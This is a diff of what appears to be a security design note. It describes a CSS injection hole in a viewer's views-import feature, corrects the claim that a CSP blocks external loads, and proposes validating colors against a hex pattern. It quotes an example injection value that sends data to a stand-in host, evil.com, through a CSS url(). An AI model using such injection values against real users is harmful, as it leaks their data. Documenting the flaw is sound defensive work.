@@ -45,8 +45,9 @@ const rails = n => n.anc.filter(a => a.k === 'group').map((g, i) =>
 
 `esc()` does not neutralise `;`, `url(`, or other CSS tokens. A views file imported via
 `⋯ › Import views…` with `"color": "red; background-image: url(https://evil.com/?c="` would inject
-the CSS. The CSP (`default-src 'none'; img-src data:`) limits external loads, but `data:` URIs are
-allowed and CSS can still restructure the page.
+the CSS. The standalone viewer HTML has **no CSP** — the policy is set only by the edit server
+(`internal/edit/server.go`), so external CSS resource requests are not blocked in the normal
+standalone flow.
 
 **Options.**
 1. Validate group colors against `^#[0-9a-fA-F]{6}$` when loading views and when creating groups.
